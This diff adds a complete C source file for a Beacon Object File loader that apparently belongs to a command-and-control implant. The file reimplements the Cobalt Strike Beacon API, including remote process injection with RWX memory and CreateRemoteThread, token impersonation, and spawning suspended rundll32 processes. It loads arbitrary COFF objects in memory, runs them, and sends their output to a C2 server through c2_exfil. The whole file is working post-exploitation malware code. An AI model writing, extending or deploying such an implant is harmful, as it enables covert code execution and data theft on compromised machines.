@@ -1,0 +1,668 @@
+#include "mod_bof.h"
+
+#ifdef _WIN32
+
+#include <windows.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include "c2_exfil.h"
+
+/* ── COFF structures ── */
+
+#pragma pack(push, 1)
+typedef struct {
+    WORD  Machine;
+    WORD  NumberOfSections;
+    DWORD TimeDateStamp;
+    DWORD PointerToSymbolTable;
+    DWORD NumberOfSymbols;
+    WORD  SizeOfOptionalHeader;
+    WORD  Characteristics;
+} coff_file_header_t;
+
+typedef struct {
+    char  Name[8];
+    DWORD VirtualSize;
+    DWORD VirtualAddress;
+    DWORD SizeOfRawData;
+    DWORD PointerToRawData;
+    DWORD PointerToRelocations;
+    DWORD PointerToLinenumbers;
+    WORD  NumberOfRelocations;
+    WORD  NumberOfLinenumbers;
+    DWORD Characteristics;
+} coff_section_t;
+
+typedef struct {
+    union {
+        char ShortName[8];
+        struct {
+            DWORD Zeroes;
+            DWORD Offset;
+        } Long;
+    } Name;
+    DWORD Value;
+    SHORT SectionNumber;
+    WORD  Type;
+    BYTE  StorageClass;
+    BYTE  NumberOfAuxSymbols;
+} coff_symbol_t;
+
+typedef struct {
+    DWORD VirtualAddress;
+    DWORD SymbolTableIndex;
+    WORD  Type;
+} coff_reloc_t;
+#pragma pack(pop)
+
+#ifndef IMAGE_SYM_CLASS_EXTERNAL
+#define IMAGE_SYM_CLASS_EXTERNAL        2
+#endif
+#ifndef IMAGE_SYM_CLASS_STATIC
+#define IMAGE_SYM_CLASS_STATIC          3
+#endif
+#ifndef IMAGE_SYM_CLASS_SECTION
+#define IMAGE_SYM_CLASS_SECTION         104
+#endif
+#ifndef IMAGE_SYM_UNDEFINED
+#define IMAGE_SYM_UNDEFINED             0
+#endif
+
+#ifndef IMAGE_REL_AMD64_ADDR64
+#define IMAGE_REL_AMD64_ADDR64          1
+#define IMAGE_REL_AMD64_ADDR32NB        3
+#define IMAGE_REL_AMD64_REL32           4
+#define IMAGE_REL_AMD64_REL32_1         5
+#define IMAGE_REL_AMD64_REL32_2         6
+#define IMAGE_REL_AMD64_REL32_3         7
+#define IMAGE_REL_AMD64_REL32_4         8
+#define IMAGE_REL_AMD64_REL32_5         9
+#endif
+
+#ifndef IMAGE_REL_I386_DIR32
+#define IMAGE_REL_I386_DIR32            6
+#define IMAGE_REL_I386_REL32            20
+#endif
+
+#ifndef IMAGE_SCN_MEM_EXECUTE
+#define IMAGE_SCN_MEM_EXECUTE           0x20000000
+#define IMAGE_SCN_MEM_READ              0x40000000
+#define IMAGE_SCN_MEM_WRITE             0x80000000
+#endif
+
+/* ── Beacon API compatibility layer ── */
+
+#define BOF_OUTPUT_MAX (1024 * 1024)
+
+static char  *g_bof_output     = NULL;
+static int    g_bof_output_len = 0;
+static int    g_bof_output_cap = 0;
+
+static void bof_output_init(void) {
+    g_bof_output_cap = 8192;
+    g_bof_output     = (char *)VirtualAlloc(NULL, g_bof_output_cap,
+                                            MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    g_bof_output_len = 0;
+    if (g_bof_output) g_bof_output[0] = '\0';
+}
+
+static void bof_output_append(const char *data, int len) {
+    if (!g_bof_output || len <= 0) return;
+    if (g_bof_output_len + len + 1 > g_bof_output_cap) {
+        int newcap = g_bof_output_cap;
+        while (newcap < g_bof_output_len + len + 1 && newcap < BOF_OUTPUT_MAX)
+            newcap *= 2;
+        if (newcap > BOF_OUTPUT_MAX) return;
+        char *nb = (char *)VirtualAlloc(NULL, newcap,
+                                        MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+        if (!nb) return;
+        memcpy(nb, g_bof_output, g_bof_output_len);
+        VirtualFree(g_bof_output, 0, MEM_RELEASE);
+        g_bof_output     = nb;
+        g_bof_output_cap = newcap;
+    }
+    memcpy(g_bof_output + g_bof_output_len, data, len);
+    g_bof_output_len += len;
+    g_bof_output[g_bof_output_len] = '\0';
+}
+
+static void bof_output_free(void) {
+    if (g_bof_output) {
+        VirtualFree(g_bof_output, 0, MEM_RELEASE);
+        g_bof_output     = NULL;
+        g_bof_output_len = 0;
+        g_bof_output_cap = 0;
+    }
+}
+
+/* Beacon data parser */
+typedef struct {
+    const unsigned char *buf;
+    int len;
+    int pos;
+} datap;
+
+static void  __attribute__((used)) BeaconDataParse(datap *dp, char *buf, int sz) {
+    dp->buf = (const unsigned char *)buf;
+    dp->len = sz;
+    dp->pos = 0;
+}
+
+static int __attribute__((used)) BeaconDataInt(datap *dp) {
+    if (dp->pos + 4 > dp->len) return 0;
+    int val;
+    memcpy(&val, dp->buf + dp->pos, 4);
+    dp->pos += 4;
+    return val;
+}
+
+static short __attribute__((used)) BeaconDataShort(datap *dp) {
+    if (dp->pos + 2 > dp->len) return 0;
+    short val;
+    memcpy(&val, dp->buf + dp->pos, 2);
+    dp->pos += 2;
+    return val;
+}
+
+static int __attribute__((used)) BeaconDataLength(datap *dp) {
+    return dp->len - dp->pos;
+}
+
+static char * __attribute__((used)) BeaconDataExtract(datap *dp, int *out_len) {
+    if (dp->pos + 4 > dp->len) { if (out_len) *out_len = 0; return NULL; }
+    int slen;
+    memcpy(&slen, dp->buf + dp->pos, 4);
+    dp->pos += 4;
+    if (slen <= 0 || dp->pos + slen > dp->len) { if (out_len) *out_len = 0; return NULL; }
+    char *ptr = (char *)(dp->buf + dp->pos);
+    dp->pos += slen;
+    if (out_len) *out_len = slen;
+    return ptr;
+}
+
+/* Beacon output functions */
+typedef struct {
+    char *buf;
+    int   len;
+    int   cap;
+} formatp;
+
+static void __attribute__((used)) BeaconFormatAlloc(formatp *fp, int cap) {
+    fp->cap = cap > 0 ? cap : 1024;
+    fp->buf = (char *)calloc(1, fp->cap);
+    fp->len = 0;
+}
+
+static void __attribute__((used)) BeaconFormatFree(formatp *fp) {
+    if (fp->buf) { free(fp->buf); fp->buf = NULL; }
+    fp->len = 0; fp->cap = 0;
+}
+
+static void __attribute__((used)) BeaconFormatReset(formatp *fp) {
+    fp->len = 0;
+    if (fp->buf) fp->buf[0] = '\0';
+}
+
+static void __attribute__((used)) BeaconFormatAppend(formatp *fp, const char *data, int len) {
+    if (!fp->buf || len <= 0) return;
+    if (fp->len + len + 1 > fp->cap) {
+        int newcap = fp->cap * 2;
+        if (newcap < fp->len + len + 1) newcap = fp->len + len + 1;
+        char *nb = (char *)realloc(fp->buf, newcap);
+        if (!nb) return;
+        fp->buf = nb;
+        fp->cap = newcap;
+    }
+    memcpy(fp->buf + fp->len, data, len);
+    fp->len += len;
+    fp->buf[fp->len] = '\0';
+}
+
+static void __attribute__((used)) BeaconFormatPrintf(formatp *fp, const char *fmt, ...) {
+    char tmp[2048];
+    va_list ap;
+    va_start(ap, fmt);
+    int n = vsnprintf(tmp, sizeof(tmp), fmt, ap);
+    va_end(ap);
+    if (n > 0) BeaconFormatAppend(fp, tmp, n);
+}
+
+static void __attribute__((used)) BeaconFormatInt(formatp *fp, int val) {
+    BeaconFormatAppend(fp, (const char *)&val, 4);
+}
+
+static char * __attribute__((used)) BeaconFormatToString(formatp *fp, int *out_len) {
+    if (out_len) *out_len = fp->len;
+    return fp->buf;
+}
+
+static void __attribute__((used)) BeaconOutput(int callbackType, const char *data, int len) {
+    (void)callbackType;
+    bof_output_append(data, len);
+}
+
+static void __attribute__((used)) BeaconPrintf(int callbackType, const char *fmt, ...) {
+    (void)callbackType;
+    char tmp[4096];
+    va_list ap;
+    va_start(ap, fmt);
+    int n = vsnprintf(tmp, sizeof(tmp), fmt, ap);
+    va_end(ap);
+    if (n > 0) bof_output_append(tmp, n);
+}
+
+static BOOL __attribute__((used)) BeaconUseToken(HANDLE tok) {
+    return ImpersonateLoggedOnUser(tok);
+}
+
+static void __attribute__((used)) BeaconRevertToken(void) {
+    RevertToSelf();
+}
+
+static BOOL __attribute__((used)) BeaconIsAdmin(void) {
+    BOOL admin = FALSE;
+    SID_IDENTIFIER_AUTHORITY auth = SECURITY_NT_AUTHORITY;
+    PSID grp = NULL;
+    if (AllocateAndInitializeSid(&auth, 2, SECURITY_BUILTIN_DOMAIN_RID,
+            DOMAIN_ALIAS_RID_ADMINS, 0, 0, 0, 0, 0, 0, &grp)) {
+        CheckTokenMembership(NULL, grp, &admin);
+        FreeSid(grp);
+    }
+    return admin;
+}
+
+static void __attribute__((used)) BeaconGetSpawnTo(BOOL x86, char *buf, int len) {
+    const char *def = x86 ? "C:\\Windows\\SysWOW64\\rundll32.exe"
+                          : "C:\\Windows\\System32\\rundll32.exe";
+    strncpy(buf, def, len - 1);
+    buf[len - 1] = '\0';
+}
+
+static HANDLE __attribute__((used)) BeaconSpawnTemporaryProcess(BOOL x86, BOOL ignoreToken,
+                                                                STARTUPINFOA *si, PROCESS_INFORMATION *pi) {
+    char path[MAX_PATH];
+    BeaconGetSpawnTo(x86, path, sizeof(path));
+    DWORD flags = CREATE_NO_WINDOW | CREATE_SUSPENDED;
+    if (!CreateProcessA(NULL, path, NULL, NULL, TRUE, flags, NULL, NULL, si, pi))
+        return NULL;
+    return pi->hProcess;
+}
+
+static void __attribute__((used)) BeaconInjectProcess(HANDLE hProc, int pid, const char *payload, int len,
+                                                       int offset, const char *arg, int alen) {
+    (void)pid; (void)arg; (void)alen;
+    void *mem = VirtualAllocEx(hProc, NULL, len, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+    if (!mem) return;
+    WriteProcessMemory(hProc, mem, payload, len, NULL);
+    HANDLE ht = CreateRemoteThread(hProc, NULL, 0,
+        (LPTHREAD_START_ROUTINE)((char *)mem + offset), NULL, 0, NULL);
+    if (ht) CloseHandle(ht);
+}
+
+static void __attribute__((used)) BeaconInjectTemporaryProcess(PROCESS_INFORMATION *pi,
+                                                                const char *payload, int len,
+                                                                int offset, const char *arg, int alen) {
+    BeaconInjectProcess(pi->hProcess, pi->dwProcessId, payload, len, offset, arg, alen);
+    ResumeThread(pi->hThread);
+    CloseHandle(pi->hThread);
+    CloseHandle(pi->hProcess);
+}
+
+static void __attribute__((used)) BeaconCleanupProcess(PROCESS_INFORMATION *pi) {
+    if (pi->hThread)  { TerminateThread(pi->hThread, 0); CloseHandle(pi->hThread); }
+    if (pi->hProcess) { TerminateProcess(pi->hProcess, 0); CloseHandle(pi->hProcess); }
+}
+
+/* DFR (Dynamic Function Resolution) */
+static HMODULE __attribute__((used)) LoadLibraryA_p(const char *name) {
+    return LoadLibraryA(name);
+}
+
+static FARPROC __attribute__((used)) GetProcAddress_p(HMODULE h, const char *name) {
+    return GetProcAddress(h, name);
+}
+
+static void __attribute__((used)) FreeLibrary_p(HMODULE h) {
+    FreeLibrary(h);
+}
+
+/* ── Beacon API symbol table ── */
+
+typedef struct {
+    const char *name;
+    void       *addr;
+} beacon_sym_t;
+
+static const beacon_sym_t g_beacon_api[] = {
+    { "BeaconDataParse",                  (void *)BeaconDataParse },
+    { "BeaconDataInt",                    (void *)BeaconDataInt },
+    { "BeaconDataShort",                  (void *)BeaconDataShort },
+    { "BeaconDataLength",                 (void *)BeaconDataLength },
+    { "BeaconDataExtract",               (void *)BeaconDataExtract },
+    { "BeaconFormatAlloc",               (void *)BeaconFormatAlloc },
+    { "BeaconFormatFree",                (void *)BeaconFormatFree },
+    { "BeaconFormatReset",               (void *)BeaconFormatReset },
+    { "BeaconFormatAppend",              (void *)BeaconFormatAppend },
+    { "BeaconFormatPrintf",              (void *)BeaconFormatPrintf },
+    { "BeaconFormatInt",                 (void *)BeaconFormatInt },
+    { "BeaconFormatToString",            (void *)BeaconFormatToString },
+    { "BeaconOutput",                    (void *)BeaconOutput },
+    { "BeaconPrintf",                    (void *)BeaconPrintf },
+    { "BeaconUseToken",                  (void *)BeaconUseToken },
+    { "BeaconRevertToken",               (void *)BeaconRevertToken },
+    { "BeaconIsAdmin",                   (void *)BeaconIsAdmin },
+    { "BeaconGetSpawnTo",                (void *)BeaconGetSpawnTo },
+    { "BeaconSpawnTemporaryProcess",     (void *)BeaconSpawnTemporaryProcess },
+    { "BeaconInjectProcess",             (void *)BeaconInjectProcess },
+    { "BeaconInjectTemporaryProcess",    (void *)BeaconInjectTemporaryProcess },
+    { "BeaconCleanupProcess",            (void *)BeaconCleanupProcess },
+    { NULL, NULL }
+};
+
+/* ── BOF thread wrapper ── */
+
+typedef void (*bof_entry_t)(char *, int);
+
+typedef struct {
+    bof_entry_t fn;
+    char *args;
+    int   args_size;
+} bof_thread_ctx_t;
+
+static DWORD WINAPI bof_thread_proc(LPVOID p) {
+    bof_thread_ctx_t *c = (bof_thread_ctx_t *)p;
+    c->fn(c->args, c->args_size);
+    return 0;
+}
+
+/* ── COFF loader engine ── */
+
+static const char *coff_get_symbol_name(const coff_symbol_t *sym,
+                                         const char *str_table) {
+    if (sym->Name.Long.Zeroes != 0)
+        return sym->Name.ShortName;
+    return str_table + sym->Name.Long.Offset;
+}
+
+static void *resolve_import(const char *name) {
+    /* check beacon API first */
+    for (const beacon_sym_t *b = g_beacon_api; b->name; b++) {
+        if (strcmp(name, b->name) == 0)
+            return b->addr;
+    }
+
+    /*
+     * BOF DFR convention: __imp_<module>$<function>
+     * e.g. __imp_KERNEL32$VirtualAlloc
+     */
+    const char *p = name;
+    if (strncmp(p, "__imp_", 6) == 0) p += 6;
+    else if (strncmp(p, "_imp_", 5) == 0) p += 5;
+    else return NULL;
+
+    char mod_name[128], func_name[128];
+    const char *sep = strchr(p, '$');
+    if (!sep) return NULL;
+
+    int mod_len = (int)(sep - p);
+    if (mod_len <= 0 || mod_len >= (int)sizeof(mod_name) - 5) return NULL;
+    memcpy(mod_name, p, mod_len);
+    mod_name[mod_len] = '\0';
+
+    /* append .dll if not present */
+    if (!strchr(mod_name, '.')) {
+        strcat(mod_name, ".dll");
+    }
+
+    strncpy(func_name, sep + 1, sizeof(func_name) - 1);
+    func_name[sizeof(func_name) - 1] = '\0';
+
+    /* handle ordinal imports: function name starting with # */
+    if (func_name[0] == '#') {
+        int ord = atoi(func_name + 1);
+        HMODULE hMod = LoadLibraryA(mod_name);
+        if (!hMod) return NULL;
+        return (void *)GetProcAddress(hMod, MAKEINTRESOURCEA(ord));
+    }
+
+    HMODULE hMod = LoadLibraryA(mod_name);
+    if (!hMod) return NULL;
+    return (void *)GetProcAddress(hMod, func_name);
+}
+
+int mod_bof_exec(const unsigned char *coff_data, int coff_size,
+                 const unsigned char *args, int args_size,
+                 const char *host, int port) {
+    (void)host; (void)port;
+
+    if (coff_size < (int)sizeof(coff_file_header_t))
+        return -1;
+
+    const coff_file_header_t *hdr = (const coff_file_header_t *)coff_data;
+
+    if (hdr->Machine != 0x8664 && hdr->Machine != 0x14c)
+        return -1;
+    if (hdr->SizeOfOptionalHeader != 0)
+        return -1;
+
+    int num_sections = hdr->NumberOfSections;
+    int num_symbols  = hdr->NumberOfSymbols;
+
+    if (num_sections <= 0 || num_sections > 96)
+        return -1;
+    if (num_symbols <= 0 || num_symbols > 65536)
+        return -1;
+
+    const coff_section_t *sections = (const coff_section_t *)(coff_data + sizeof(coff_file_header_t));
+    const coff_symbol_t  *symbols  = (const coff_symbol_t *)(coff_data + hdr->PointerToSymbolTable);
+    const char *str_table = (const char *)&symbols[num_symbols];
+
+    /* allocate memory for each section */
+    unsigned char **sec_mem = (unsigned char **)calloc(num_sections, sizeof(unsigned char *));
+    if (!sec_mem) return -1;
+
+    for (int i = 0; i < num_sections; i++) {
+        int sz = sections[i].SizeOfRawData;
+        if (sz < (int)sections[i].VirtualSize)
+            sz = (int)sections[i].VirtualSize;
+        if (sz <= 0) sz = 64;
+        sec_mem[i] = (unsigned char *)VirtualAlloc(NULL, sz,
+                        MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+        if (!sec_mem[i]) {
+            for (int j = 0; j < i; j++)
+                VirtualFree(sec_mem[j], 0, MEM_RELEASE);
+            free(sec_mem);
+            return -1;
+        }
+        memset(sec_mem[i], 0, sz);
+        if (sections[i].SizeOfRawData > 0 &&
+            (int)(sections[i].PointerToRawData + sections[i].SizeOfRawData) <= coff_size) {
+            memcpy(sec_mem[i], coff_data + sections[i].PointerToRawData,
+                   sections[i].SizeOfRawData);
+        }
+    }
+
+    /* resolve function pointers for imports (store resolved addresses) */
+    void **sym_addrs = (void **)calloc(num_symbols, sizeof(void *));
+    if (!sym_addrs) {
+        for (int i = 0; i < num_sections; i++)
+            VirtualFree(sec_mem[i], 0, MEM_RELEASE);
+        free(sec_mem);
+        return -1;
+    }
+
+    for (int i = 0; i < num_symbols; i++) {
+        if (symbols[i].StorageClass == IMAGE_SYM_CLASS_EXTERNAL &&
+            symbols[i].SectionNumber == IMAGE_SYM_UNDEFINED) {
+            const char *name = coff_get_symbol_name(&symbols[i], str_table);
+            sym_addrs[i] = resolve_import(name);
+        }
+        i += symbols[i].NumberOfAuxSymbols;
+    }
+
+    /* apply relocations */
+    for (int s = 0; s < num_sections; s++) {
+        if (sections[s].NumberOfRelocations == 0) continue;
+        if ((int)(sections[s].PointerToRelocations +
+                  sections[s].NumberOfRelocations * sizeof(coff_reloc_t)) > coff_size)
+            continue;
+
+        const coff_reloc_t *relocs = (const coff_reloc_t *)
+            (coff_data + sections[s].PointerToRelocations);
+
+        for (int r = 0; r < sections[s].NumberOfRelocations; r++) {
+            DWORD sym_idx = relocs[r].SymbolTableIndex;
+            if ((int)sym_idx >= num_symbols) continue;
+
+            void *target = NULL;
+            const coff_symbol_t *sym = &symbols[sym_idx];
+
+            if (sym->StorageClass == IMAGE_SYM_CLASS_EXTERNAL &&
+                sym->SectionNumber == IMAGE_SYM_UNDEFINED) {
+                target = sym_addrs[sym_idx];
+            } else if (sym->SectionNumber > 0 && sym->SectionNumber <= num_sections) {
+                target = sec_mem[sym->SectionNumber - 1] + sym->Value;
+            }
+
+            if (!target) continue;
+
+            unsigned char *patch_addr = sec_mem[s] + relocs[r].VirtualAddress;
+
+            if (hdr->Machine == 0x8664) {
+                switch (relocs[r].Type) {
+                case IMAGE_REL_AMD64_ADDR64:
+                    *(UINT64 *)patch_addr += (UINT64)(ULONG_PTR)target;
+                    break;
+                case IMAGE_REL_AMD64_ADDR32NB:
+                    *(DWORD *)patch_addr = (DWORD)(
+                        (ULONG_PTR)target - ((ULONG_PTR)patch_addr + 4));
+                    break;
+                case IMAGE_REL_AMD64_REL32:
+                    *(DWORD *)patch_addr += (DWORD)(
+                        (ULONG_PTR)target - ((ULONG_PTR)patch_addr + 4));
+                    break;
+                case IMAGE_REL_AMD64_REL32_1:
+                    *(DWORD *)patch_addr += (DWORD)(
+                        (ULONG_PTR)target - ((ULONG_PTR)patch_addr + 5));
+                    break;
+                case IMAGE_REL_AMD64_REL32_2:
+                    *(DWORD *)patch_addr += (DWORD)(
+                        (ULONG_PTR)target - ((ULONG_PTR)patch_addr + 6));
+                    break;
+                case IMAGE_REL_AMD64_REL32_3:
+                    *(DWORD *)patch_addr += (DWORD)(
+                        (ULONG_PTR)target - ((ULONG_PTR)patch_addr + 7));
+                    break;
+                case IMAGE_REL_AMD64_REL32_4:
+                    *(DWORD *)patch_addr += (DWORD)(
+                        (ULONG_PTR)target - ((ULONG_PTR)patch_addr + 8));
+                    break;
+                case IMAGE_REL_AMD64_REL32_5:
+                    *(DWORD *)patch_addr += (DWORD)(
+                        (ULONG_PTR)target - ((ULONG_PTR)patch_addr + 9));
+                    break;
+                }
+            } else {
+                switch (relocs[r].Type) {
+                case IMAGE_REL_I386_DIR32:
+                    *(DWORD *)patch_addr += (DWORD)(ULONG_PTR)target;
+                    break;
+                case IMAGE_REL_I386_REL32:
+                    *(DWORD *)patch_addr += (DWORD)(
+                        (ULONG_PTR)target - ((ULONG_PTR)patch_addr + 4));
+                    break;
+                }
+            }
+        }
+    }
+
+    /* set section protections */
+    for (int i = 0; i < num_sections; i++) {
+        DWORD prot = PAGE_READONLY;
+        DWORD ch   = sections[i].Characteristics;
+        int exec   = ch & IMAGE_SCN_MEM_EXECUTE;
+        int wr     = ch & IMAGE_SCN_MEM_WRITE;
+        if (exec && wr)        prot = PAGE_EXECUTE_READWRITE;
+        else if (exec)         prot = PAGE_EXECUTE_READ;
+        else if (wr)           prot = PAGE_READWRITE;
+        int sz = sections[i].SizeOfRawData;
+        if (sz < (int)sections[i].VirtualSize)
+            sz = (int)sections[i].VirtualSize;
+        if (sz <= 0) sz = 64;
+        DWORD old;
+        VirtualProtect(sec_mem[i], sz, prot, &old);
+    }
+
+    /* find entry point: "go" or "_go" */
+    void *entry = NULL;
+    for (int i = 0; i < num_symbols; i++) {
+        if (symbols[i].StorageClass == IMAGE_SYM_CLASS_EXTERNAL &&
+            symbols[i].SectionNumber > 0) {
+            const char *name = coff_get_symbol_name(&symbols[i], str_table);
+            if (strcmp(name, "go") == 0 || strcmp(name, "_go") == 0) {
+                entry = sec_mem[symbols[i].SectionNumber - 1] + symbols[i].Value;
+                break;
+            }
+        }
+        i += symbols[i].NumberOfAuxSymbols;
+    }
+
+    int ret = -1;
+    if (entry) {
+        bof_output_init();
+
+        bof_thread_ctx_t tctx;
+        tctx.fn        = (bof_entry_t)entry;
+        tctx.args      = (char *)args;
+        tctx.args_size = args_size;
+
+        HANDLE hThread = CreateThread(NULL, 0, bof_thread_proc, &tctx, 0, NULL);
+        if (hThread) {
+            DWORD wait = WaitForSingleObject(hThread, 60000);
+            if (wait == WAIT_TIMEOUT) {
+                TerminateThread(hThread, 1);
+                bof_output_append("[!] BOF timed out (60s)\n", 24);
+            } else {
+                DWORD exitCode = 0;
+                GetExitCodeThread(hThread, &exitCode);
+                if (exitCode != 0 && exitCode != STILL_ACTIVE) {
+                    char err[128];
+                    int elen = snprintf(err, sizeof(err),
+                        "[!] BOF thread exited with code 0x%08lx\n", exitCode);
+                    bof_output_append(err, elen);
+                }
+            }
+            CloseHandle(hThread);
+        } else {
+            ((bof_entry_t)entry)((char *)args, args_size);
+        }
+
+        if (g_bof_output && g_bof_output_len > 0) {
+            c2_exfil("BOF_OUTPUT", g_bof_output, g_bof_output_len);
+            ret = 0;
+        } else {
+            c2_exfil("BOF_OUTPUT", "[*] BOF executed (no output)\n", 29);
+            ret = 0;
+        }
+        bof_output_free();
+    } else {
+        c2_exfil("BOF_OUTPUT", "[!] BOF entry 'go' not found\n", 29);
+    }
+
+    /* cleanup */
+    for (int i = 0; i < num_sections; i++) {
+        int sz = sections[i].SizeOfRawData;
+        if (sz < (int)sections[i].VirtualSize)
+            sz = (int)sections[i].VirtualSize;
+        if (sz <= 0) sz = 64;
+        memset(sec_mem[i], 0, sz);
+        VirtualFree(sec_mem[i], 0, MEM_RELEASE);
+    }
+    free(sec_mem);
+    free(sym_addrs);
+
+    return ret;
+}
+
+#endif
